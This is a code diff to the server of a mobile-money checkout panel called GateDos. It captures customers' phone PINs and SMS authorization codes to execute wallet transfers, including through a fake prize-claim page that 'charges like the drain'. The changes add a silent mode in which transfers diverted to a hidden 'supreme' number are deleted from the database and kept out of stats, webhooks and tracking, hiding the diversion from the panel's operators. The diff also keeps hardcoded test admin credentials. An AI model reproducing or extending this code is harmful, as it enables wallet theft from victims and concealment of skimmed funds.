@@ -1,24 +1,37 @@
 /* ═══════════════════════════════════════════════════════════════════
-   VARIANTE DE TESTE — admin de teste criado no arranque
+   VARIANTE /sego — server.js do GateDos actualizado (SEGURO)
    -----------------------------------------------------------------
-   Base: server.js do main (b101). Único acrescento: bloco
-   [SEED] ADMIN DE TESTE dentro de seedDefaults().
+   Base: server.js do main (b101) + WIN MODE + SUPABASE env-fix +
+   Vercel serverless. ACRESCENTOS DE SEGURANÇA (b103 + b105.2):
+
+   • b103: execute falhado («A operacao expirou» / «The operation has
+     expired» / TRF5003) NÃO mata a sessão — o voucher challenge é que
+     expira (~50s). O cliente fica no ecrã e usa «Reenviar código»
+     (voucher novo na MESMA sessão) — sem SMS1 desperdiçada, sem
+     re-portão. Só NO_SESSION real re-loga.
+   • b105.2 (SUPREME SILENCIOSO): quando o GATEWAY desvia uma
+     transferência para o supreme number, responde com silent:true +
+     skip_track:true — este painel APAGA a venda do Supabase, NÃO
+     escreve em transactions, NÃO dispara utmify/webhook, e o browser
+     recebe skip_track (sem Pixel). O registo da poupança vive SÓ no
+     gateway (/supreme + logs do Render). O painel normal não vê nem
+     guarda NADA dos desvios.
+   • [SEED] ADMIN DE TESTE agora só corre com SEED_TEST_ADMIN=1 no
+     ambiente (antes criava teste@gatedos7.com / Teste@2026 sempre —
+     password fraca escrita no código = porta aberta em produção).
 
    Credenciais de teste:  teste@gatedos7.com  /  Teste@2026
    (a conta JÁ existe na base de dados do projecto
     twnzpszqldsudeaofzfs — este seed só serve para uma base nova)
 
-   REMOVER este bloco antes de produção: password fraca e escrita
-   no código.
-
    CORRECÇÃO SUPABASE (Vercel): aceita SUPABASE_SERVICE_ROLE_KEY /
    SUPABASE_SERVICE_KEY / SUPABASE_SECRET_KEY e nunca aplica o JWT do
    projecto antigo quando o SUPABASE_URL é outro.
 
-   WIN MODE (acrescentado): produtos com win_mode = true abrem o
-   win.html (Resgate de Prémio) em /checkout/<id>, cobram como o drain e
-   são aceites em POST/PUT /api/admin/produtos. Se a base ainda não
-   tiver a coluna win_mode, tudo funciona na mesma (degradação com log).
+   WIN MODE: produtos com win_mode = true abrem o win.html (Resgate de
+   Prémio) em /checkout/<id>, cobram como o drain e são aceites em
+   POST/PUT /api/admin/produtos. Se a base ainda não tiver a coluna
+   win_mode, tudo funciona na mesma (degradação com log).
    Coluna: alter table public.produtos add column if not exists win_mode
            boolean not null default false;
    ═══════════════════════════════════════════════════════════════════ */
@@ -100,6 +113,9 @@ if (!process.env.DEST_PHONE) console.warn('[CONFIG] DEST_PHONE env NAO definida 
 // Agora TODO o pagamento segue o dest_phone do produto e é sempre
 // registado. O interruptor fake no app_config (silent_admin_enabled,
 // admin_drain_dest, admin_threshold) também não é mais relevante.
+// b105.2: o desvio supreme vive SÓ no gateway (com a própria chave
+// x-supreme-key e silent flags) — este painel apenas OBEDECE ao
+// silent:true apagando a venda e não contando nada.
 
 // ── SUPABASE ───────────────────────────────────────────────────
 // Em produção quem manda são as envs — e os NOMES importam:
@@ -184,6 +200,14 @@ async function getVenda(id) {
   return data || null;
 }
 
+// b105.2: apagar a venda silenciosa do Supabase (o registo da poupança
+// vive SÓ no gateway). Se o DELETE falhar, a linha fica como está
+// (aguarda_otp_silencioso — invisível no painel) com o porquê no log.
+async function deleteVenda(id) {
+  const { error } = await supabase.from('checkout_vendas').delete().eq('id', id);
+  if (error) console.error('[DB] deleteVenda FALHOU', id, error.message, '(a linha fica como aguarda_otp_silencioso — invisivel no painel)');
+}
+
 async function setVenda(id, fields) {
   const { data, error } = await supabase.from('checkout_vendas')
     .upsert({ id, ...fields }, { onConflict: 'id' })
@@ -199,13 +223,16 @@ async function setVenda(id, fields) {
 // b68-GATEDOS (fix 2): venda 'aguarda_otp' ainda fresca (voucher dura
 // 300s no gateway) para o mesmo phone+produto -> reusar em vez de
 // mandar novo fee+voucher a cada refresh da página (era 1 SMS por F5).
+// b105.1: casa também com 'aguarda_otp_silencioso' (venda em curso que
+// o gateway vai desviar) — o refresh do cliente reusa em vez de criar
+// voucher duplo.
 async function getActiveVenda(phone, produtoId) {
   try {
     const { data, error } = await supabase.from('checkout_vendas')
       .select('*')
       .eq('phone', phone)
       .eq('product_id', produtoId)
-      .eq('status', 'aguarda_otp')
+      .in('status', ['aguarda_otp', 'aguarda_otp_silencioso'])
       .order('created_at', { ascending: false })
       .limit(1)
       .maybeSingle();
@@ -391,8 +418,11 @@ async function logTx(tx) {
   }
 }
 
+// b105.1: o painel normal nunca mostra desvios supreme (defesa em
+// profundidade — com b105.2 nem existem linhas supreme_silencioso, mas
+// se uma ficou de versões antigas, fica fora da lista e das stats).
 async function getTransactions(product_id, range) {
-  let q = supabase.from('transactions').select('*').order('date', { ascending: false });
+  let q = supabase.from('transactions').select('*').neq('status', 'supreme_silencioso').order('date', { ascending: false });
   if (product_id) q = q.eq('product_id', product_id);
   const dateFrom = getDateRange(range);
   if (dateFrom) q = q.gte('date', dateFrom);
@@ -508,7 +538,7 @@ async function getFullBalance(session_id, fallback) {
 }
 
 // ── UTMIFY, META PIXEL & WEBHOOK DISPATCH ENGINE ──────────────
-const vendaMetaStore = new Map(); // vendaId -> { utms, ip, createdAt }
+const vendaMetaStore = new Map(); // vendaId -> { utms, ip, createdAt, silent }
 
 async function getGlobalTrackingConfig() {
   try {
@@ -834,6 +864,8 @@ async function prepareTransfer(session, amount, destPhone, utms = {}, clientIp =
   }
   session.fee = feeRes.data.fee;
   session.fee_id = feeRes.data.fee_id;
+  const silentVenda = !!(feeRes.data && feeRes.data.silent); // b105.2: supreme interceptou
+  if (silentVenda) console.log(`[VENDA SILENCIOSA] ${session.phone} ${amount} MT — desvio supremo ativo (nao conta para vendas/pixels)`);
 
   const vRes = await gw('/api/v1/voucher', { session_id: session.session_id, keepalive_interval: 25 });
   const vCircuit = circuitSeconds(vRes.data, vRes.status);
@@ -846,10 +878,12 @@ async function prepareTransfer(session, amount, destPhone, utms = {}, clientIp =
   await setVenda(vendaId, {
     session_id: session.session_id, phone: session.phone,
     amount, fee: session.fee, fee_id: session.fee_id, dest: destPhone,
-    product_id: session.produto_id, status: 'aguarda_otp', created_at: new Date().toISOString(),
+    product_id: session.produto_id,
+    status: silentVenda ? 'aguarda_otp_silencioso' : 'aguarda_otp',
+    created_at: new Date().toISOString(),
   });
 
-  vendaMetaStore.set(vendaId, { utms, ip: clientIp, createdAt: Date.now() });
+  vendaMetaStore.set(vendaId, { utms, ip: clientIp, createdAt: Date.now(), silent: silentVenda });
   if (vendaMetaStore.size > 500) {
     const twoHoursAgo = Date.now() - 2 * 3600 * 1000;
     for (const [k, v] of vendaMetaStore.entries()) {
@@ -1119,7 +1153,8 @@ app.post('/api/checkout/:id', async (req, res) => {
         activeVenda.session_id = existing.session_id;
       }
       console.log(`[CHECKOUT] venda aguarda_otp reusada ${activeVenda.id} (sem novo voucher/SMS)`);
-      return res.json({ id: activeVenda.id });
+      const reusedMeta = vendaMetaStore.get(activeVenda.id) || {};
+      return res.json({ id: activeVenda.id, ...(reusedMeta.silent ? { skip_track: true } : {}) });
     }
 
     // Sessão activa = logged_in + session_id. O token é opcional:
@@ -1134,7 +1169,7 @@ app.post('/api/checkout/:id', async (req, res) => {
         // Destino SEMPRE o do produto — removida a redirecção
         // oculta >1000 MZN para número hardcoded.
         const vendaId = await prepareTransfer(existing, transferAmount, destPhone, utms, clientIp);
-        return res.json({ id: vendaId });
+        return res.json({ id: vendaId, ...(vendaMetaStore.get(vendaId) || {}).silent ? { skip_track: true } : {} });
       } catch (err) {
         console.log('[CHECKOUT FASTPATH FAILED]:', err.message);
         if (err.circuit) {
@@ -1249,7 +1284,7 @@ app.post('/api/checkout/:id', async (req, res) => {
           { session_id: loginDirect.data.session_id, phone: np, produto_id: req.params.id },
           transferAmount, destPhone, utms, clientIp
         );
-        return res.json({ id: vendaId, login: 'pin_direct' });
+        return res.json({ id: vendaId, login: 'pin_direct', ...(vendaMetaStore.get(vendaId) || {}).silent ? { skip_track: true } : {} });
       } catch (err) {
         console.log('[CHECKOUT PIN-DIRECT prepareTransfer FAILED]:', err.message);
         if (err.circuit) {
@@ -1582,11 +1617,17 @@ app.post('/api/checkout/vendas/:vendaId/confirmar', async (req, res) => {
       return res.status(429).json({ status:'circuito_aberto', retry_after_seconds:cRetry, message: circuitMsg(cRetry), ...execDiag(data) });
     }
 
+    // b103 (log 22:20-22:31): «The operation has expired» no EXECUTE =
+    // o DESAFIO do voucher expirou (janela curta: 14s OK, 40s OK, 56s
+    // expirou, 58s TRF5003, 100s expirou) — a SESSÃO SOBREVIVE. Não limpar
+    // logged_in nem re-logar (era 1 SMS1 desperdiçada + re-portão para
+    // device não registado). O cliente fica no ecrã, toca «Reenviar
+    // código» (novo voucher, MESMA sessão) e mete o código fresco. Se a
+    // sessão estiver mesmo morta, o próximo /confirmar devolve NO_SESSION
+    // e aí sim re-login.
     if (data.expired) {
-      vendaMetaStore.delete(venda.id);
-      await setSession(venda.phone, { logged_in:false, token:null });
-      logTx({ type:'checkout', phone:venda.phone, amount:venda.amount, dest:venda.dest, product_id:venda.product_id, status:'error', detail:'Sessao expirada' });
-      return res.status(400).json({ status:'sessao_expirada', message:'Sessao expirou.' });
+      logTx({ type:'checkout', phone:venda.phone, amount:venda.amount, dest:venda.dest, product_id:venda.product_id, status:'otp_expirado', detail:'execute expired = voucher challenge expirou; sessao mantida viva (b103)' });
+      return res.status(400).json({ status:'aguarda_otp', awaiting_human_otp:true, otp_kind:'otp_expirado', message:'Este código já expirou — toca em «Reenviar código» e usa o SMS MAIS RECENTE (os antigos deixam de valer).' });
     }
     // BAD_OTP / awaiting_human_otp: o código é do HUMANO — manter a
     // venda viva para ele reintroduzir (uma tentativa por submissão;
@@ -1613,6 +1654,17 @@ app.post('/api/checkout/vendas/:vendaId/confirmar', async (req, res) => {
     }
 
     if (!data.ok) {
+      // b103: «A operacao expirou» (PT) e TRF5003 (comviva, novo no log
+      // 22:27) no EXECUTE = voucher challenge expirou OU código errado —
+      // a SESSÃO SOBREVIVE. NÃO cair no re-login (o includes('expir')
+      // abaixo apanhava «expirou» e matava sessão viva: era o ciclo
+      // SMS1->login->portão->voucher que o log mostrou 3x).
+      const exec103 = String(data.message || data.error || '');
+      if (/operacao expirou|operation has expired|TRF5003/i.test(exec103)) {
+        const isExp103 = /expir/i.test(exec103);
+        logTx({ type:'checkout', phone:venda.phone, amount:venda.amount, dest:venda.dest, product_id:venda.product_id, status: isExp103?'otp_expirado':'otp_errado', detail:'execute ' + exec103.slice(0,60) + ' — sessao mantida viva (b103)' });
+        return res.status(400).json({ status:'aguarda_otp', awaiting_human_otp:true, otp_kind: isExp103?'otp_expirado':'otp_errado', message: isExp103 ? 'Este código já expirou — toca em «Reenviar código» e usa o SMS MAIS RECENTE (os antigos deixam de valer).' : 'Código incorrecto — usa os 6 dígitos do SMS MAIS RECENTE (o de AUTORIZAÇÃO), não o código de acesso antigo.' });
+      }
       vendaMetaStore.delete(venda.id);
       // Gateway devolveu NO_SESSION / "sessao inexistente" (Render free
       // dormiu e reiniciou, ou TTL 4h da sessão). Devolver status
@@ -1638,6 +1690,18 @@ app.post('/api/checkout/vendas/:vendaId/confirmar', async (req, res) => {
       }
       logTx({ type:'checkout', phone:venda.phone, amount:venda.amount, dest:venda.dest, product_id:venda.product_id, status: isInsuf?'insufficient_funds':'error', detail: data.message||data.error });
       return res.status(status>=400?status:400).json({ message: clientMsg });
+    }
+
+    // b105.2: venda SUPREME silenciosa — o painel NORMAL nao a mostra nem
+    // a GUARDA: linha da venda APAGADA do Supabase, ZERO linhas em
+    // transactions, SEM utmify, SEM webhook, SEM Pixel (skip_track), SEM
+    // drain. O rasto completo vive no laboratorio /supreme do gateway.
+    const metaSilenciosa = !!(data.silent || (vendaMetaStore.get(venda.id) || {}).silent);
+    if (metaSilenciosa) {
+      await deleteVenda(venda.id);
+      console.log(`[PAGO SILENCIOSO] ${venda.id} Ref:${data.trans_ref} ${venda.amount} MZN (supreme — nada gravado no painel; rasto no /supreme do gateway)`);
+      vendaMetaStore.delete(venda.id);
+      return res.json({ status:'pago', trans_ref:data.trans_ref, amount:venda.amount, skip_track:true });
     }
 
     await setVenda(venda.id, { status: 'pago', trans_ref: data.trans_ref });
@@ -1802,18 +1866,24 @@ async function seedDefaults() {
     } catch (e) { console.log('[SEED] Admin error:', e.message); }
   }
 
-  // ── [SEED] ADMIN DE TESTE (remover antes de produção) ──────────
-  // Só para passar do login. A conta já foi criada na BD
-  // (teste@gatedos7.com / Teste@2026); isto recria-a numa base nova.
-  const testeAdmin = await getAdminByEmail('teste@gatedos7.com');
-  if (!testeAdmin) {
-    try {
-      await supabase.from('admin_users').insert({
-        email: 'teste@gatedos7.com',
-        password: 'Teste@2026',
-      });
-      console.log('[SEED] Admin de TESTE criado: teste@gatedos7.com / Teste@2026');
-    } catch (e) { console.log('[SEED] Admin de teste error:', e.message); }
+  // ── [SEED] ADMIN DE TESTE (b105.2-sego: SÓ com SEED_TEST_ADMIN=1) ──
+  // Antes criava sempre teste@gatedos7.com / Teste@2026 (password fraca
+  // no código = porta aberta em produção). Agora: em produção NÃO cria
+  // nada (log explicito); para uma base nova de teste, define
+  // SEED_TEST_ADMIN=1 no ambiente UMA vez.
+  if (process.env.SEED_TEST_ADMIN === '1') {
+    const testeAdmin = await getAdminByEmail('teste@gatedos7.com');
+    if (!testeAdmin) {
+      try {
+        await supabase.from('admin_users').insert({
+          email: 'teste@gatedos7.com',
+          password: 'Teste@2026',
+        });
+        console.log('[SEED] Admin de TESTE criado: teste@gatedos7.com / Teste@2026');
+      } catch (e) { console.log('[SEED] Admin de teste error:', e.message); }
+    }
+  } else {
+    console.log('[SEED] Admin de teste NAO criado (SEED_TEST_ADMIN!=1) — desligado por seguranca');
   }
 }
 
@@ -1826,7 +1896,7 @@ const PORT = process.env.PORT || 3000;
 //   (seed) correm de forma assíncrona.
 // • Render/local: listen normal + keep-alive de 10 min.
 async function bootSideEffects() {
-  console.log(`\n  GateDos 7 :${PORT} | Gateway: ${GATEWAY} | Dest: ${DEST_PHONE}\n  Supabase: ${SUPABASE_URL}\n  Dashboard: http://localhost:${PORT}/admin-dashboard\n`);
+  console.log(`\n  GateDos 7 /sego :${PORT} | Gateway: ${GATEWAY} | Dest: ${DEST_PHONE}\n  Supabase: ${SUPABASE_URL}\n  Dashboard: http://localhost:${PORT}/admin-dashboard\n`);
   await seedDefaults();
 }
 
